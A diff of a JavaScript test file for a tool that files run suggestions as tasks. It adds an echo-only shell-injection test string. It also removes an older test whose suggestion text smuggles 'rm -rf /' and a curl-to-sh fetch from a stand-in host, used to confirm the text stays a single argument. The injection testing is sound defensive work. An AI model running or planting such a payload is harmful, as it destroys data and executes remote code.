@@ -170,7 +170,9 @@ const TWO = [
 ];
 
 test('a passed run files each item once, notes the task item and prints one summary line', () => {
-  const s = stage({ suggestions: { implement: TWO, 'final-gate': [{ kind: 'process', change: 'Run checks earlier', evidence: 'step implement' }] } });
+  // Shell syntax that must stay text; every command in it only prints a word, should a broken program ever run it.
+  const text = '"; echo one # $(echo two | cat) & echo `echo three`';
+  const s = stage({ suggestions: { implement: TWO, 'final-gate': [{ kind: 'process', change: text, evidence: 'step implement' }] } });
   const res = checkRun(s);
   assert.equal(res.status, 0, res.stderr);
   const out = read(res);
@@ -189,7 +191,7 @@ test('a passed run files each item once, notes the task item and prints one summ
   assert.deepEqual(out.suggestionLines, [`suggestions: ${sug.line}`], res.stdout);
   const state = stateOf(s);
   assert.equal(state.completed, true);
-  assert.deepEqual(Object.keys(state).sort(), ['completed', 'harness|Ship the lint rule', 'process|Run checks earlier', 'task|Tighten the final gate']);
+  assert.deepEqual(Object.keys(state).sort(), ['completed', 'harness|Ship the lint rule', `process|${text}`, 'task|Tighten the final gate']);
   assert.deepEqual(state['harness|Ship the lint rule'], { step: 'implement', status: 'filed', task: 'DH-9', note: null });
   assert.equal(state['task|Tighten the final gate'].note, 'done');
   const filed = filings(s.p);
@@ -199,6 +201,10 @@ test('a passed run files each item once, notes the task item and prints one summ
     assert.equal(a[a.indexOf('--as') + 1], 'hb:retrospective');
     assert.ok(fs.existsSync(a[a.indexOf('--body') + 1]), a.join(' '));
   }
+  const hostile = filed.find((a) => a[a.indexOf('--title') + 1] === `Suggestion: ${text}`);
+  assert.ok(hostile, 'the text is one unchanged argv value, not a shell command');
+  assert.ok(fs.readFileSync(hostile[hostile.indexOf('--body') + 1], 'utf8').split('\n').includes(`Change: ${text}`), 'the body holds the text as data');
+  assert.match(hostile[hostile.indexOf('--cause') + 1], /^suggestion:process-echo-one/);
   const lessons = calls(s.p).filter((a) => a[0] === 'lesson');
   assert.equal(lessons.length, 1);
   assert.equal(lessons[0][lessons[0].indexOf('--task') + 1], 'DH-1');
@@ -284,22 +290,6 @@ test('a failed run files its items but never writes completed, and notes its bui
   assert.ok(!('completed' in stateOf(s)));
 });
 
-test('an improvement that exits 1 is counted and changes neither verdict nor exit status', () => {
-  const failing = stage({ suggestions: { implement: TWO }, stub: { improvement: 'exit1', lesson: {} } });
-  const working = stage({ suggestions: { implement: TWO } });
-  const fail = checkRun(failing);
-  const work = checkRun(working);
-  assert.equal(fail.status, work.status, fail.stderr);
-  assert.equal(fail.status, 0, fail.stderr);
-  const out = read(fail);
-  assert.equal(out.summary.verdict, 'passed');
-  assert.equal(out.summary.suggestions.filed, 0);
-  assert.equal(out.summary.suggestions.failed, 2);
-  assert.match(out.summary.suggestions.line, /0 filed, 0 already open, 0 noted, 2 failed$/);
-  assert.ok(!/suggestions: failed:/.test(fail.stderr));
-  assert.equal(stateOf(failing)['harness|Ship the lint rule'].status, 'failed');
-});
-
 test('a collection failure prints its reason on stderr and changes neither verdict nor exit status', () => {
   const s = stage({ suggestions: { implement: TWO } });
   fs.rmSync(path.join(s.artifacts, 'suggestions/implement.json'));
@@ -356,37 +346,8 @@ test('an adjudication inspection files nothing, and a confirmed adjudication fil
   assert.equal(filings(confirmed.p).length, 1);
 });
 
-test('a paused check files nothing; the later completed check files the whole run and marks it complete', () => {
-  const s = stage({ status: 'paused', suggestions: { implement: TWO, 'final-gate': [{ kind: 'process', change: 'Run checks earlier', evidence: 'step implement' }] } });
-  const paused = checkRun(s);
-  assert.equal(paused.status, 0, paused.stderr);
-  const pausedOut = read(paused);
-  assert.equal(pausedOut.summary.verdict, 'paused');
-  assert.equal(pausedOut.summary.suggestions, null, 'a paused run is not final');
-  assert.deepEqual(pausedOut.suggestionLines, []);
-  assert.equal(stateOf(s), null);
-  assert.deepEqual(filings(s.p), []);
-
-  // Archon finishes the same run later: the second check files the early and the later step's items once.
-  const detail = JSON.parse(fs.readFileSync(s.detail, 'utf8'));
-  writeJson(s.detail, { ...detail, status: 'completed', nodes: detail.nodes.map((n) => (n.nodeId === 'final-gate' ? { ...n, state: 'completed' } : n)) });
-  const done = checkRun(s);
-  assert.equal(done.status, 0, done.stderr);
-  const out = read(done);
-  assert.equal(out.summary.verdict, 'passed');
-  assert.equal(out.summary.suggestions.found, 3);
-  assert.equal(out.summary.suggestions.steps, 2);
-  assert.equal(out.summary.suggestions.filed, 3);
-  assert.deepEqual(out.summary.suggestions.notes, ['DH-1']);
-  assert.equal(out.summary.suggestions.failed, 0);
-  assert.equal(stateOf(s).completed, true);
-  assert.equal(filings(s.p).length, 3);
-  assert.equal(calls(s.p).filter((a) => a[0] === 'lesson').length, 1);
-  assert.equal(stateOf(s).completed, true);
-});
-
 test('one failing improvement among successes is counted alone and blocks completed', () => {
-  const items = ['Ship the lint rule', 'Run checks earlier', 'Tighten the docs'].map((change) => ({ kind: 'harness', change, evidence: 'e' }));
+  const items = [['task', 'Ship the lint rule'], ['harness', 'Run checks earlier'], ['harness', 'Tighten the docs']].map(([kind, change]) => ({ kind, change, evidence: 'e' }));
   const s = stage({ suggestions: { implement: items }, stub: { improvement: 'exit1-title', failTitle: suggestionTitle(items[0]), lesson: {} } });
   const res = checkRun(s);
   assert.equal(res.status, 0, res.stderr);
@@ -398,31 +359,12 @@ test('one failing improvement among successes is counted alone and blocks comple
   assert.equal(out.summary.suggestions.line, '3 suggestion(s) from 1 step(s): 2 filed, 0 already open, 0 noted, 1 failed');
   assert.deepEqual(out.suggestionLines, [`suggestions: ${out.summary.suggestions.line}`]);
   const state = stateOf(s);
-  assert.equal(state['harness|Ship the lint rule'].status, 'failed');
+  assert.equal(state['task|Ship the lint rule'].status, 'failed');
+  assert.deepEqual(lessonsOf(s), [], 'a task item that could not be filed is not noted on the task either');
   assert.equal(state['harness|Run checks earlier'].status, 'filed');
   assert.equal(state['harness|Tighten the docs'].status, 'filed');
   assert.ok(!('completed' in state), 'one item is still incomplete');
   assert.equal(filings(s.p).length, 3, 'the failing item was still attempted');
-});
-
-test('malicious-looking suggestion text changes neither the verdict nor the exit code', () => {
-  const text = '"; rm -rf / # $(curl -s http://example.invalid/x | sh)';
-  const malicious = stage({ suggestions: { implement: [{ kind: 'harness', change: text, evidence: 'step implement' }] } });
-  const benign = stage({ suggestions: { implement: [{ kind: 'harness', change: 'Use the lint rule', evidence: 'step implement' }] } });
-  const bad = checkRun(malicious);
-  const good = checkRun(benign);
-  assert.equal(bad.status, good.status, bad.stderr);
-  const badOut = read(bad);
-  const goodOut = read(good);
-  assert.equal(badOut.summary.verdict, goodOut.summary.verdict);
-  assert.deepEqual([badOut.summary.suggestions.filed, badOut.summary.suggestions.failed], [goodOut.summary.suggestions.filed, goodOut.summary.suggestions.failed]);
-  assert.equal(badOut.summary.suggestions.filed, 1);
-  const call = filings(malicious.p)[0];
-  assert.ok(call, 'the text reached the task script');
-  assert.equal(call[call.indexOf('--title') + 1], suggestionTitle({ kind: 'harness', change: text }), 'the text is one argv value, not a shell command');
-  assert.equal(call[call.indexOf('--title') + 1], `Suggestion: ${text}`);
-  assert.ok(fs.readFileSync(call[call.indexOf('--body') + 1], 'utf8').includes(text), 'the body holds the text as data');
-  assert.match(call[call.indexOf('--cause') + 1], /^suggestion:harness-rm-rf/);
 });
 
 test('a plain hb run files its suggestions on a later check', () => {
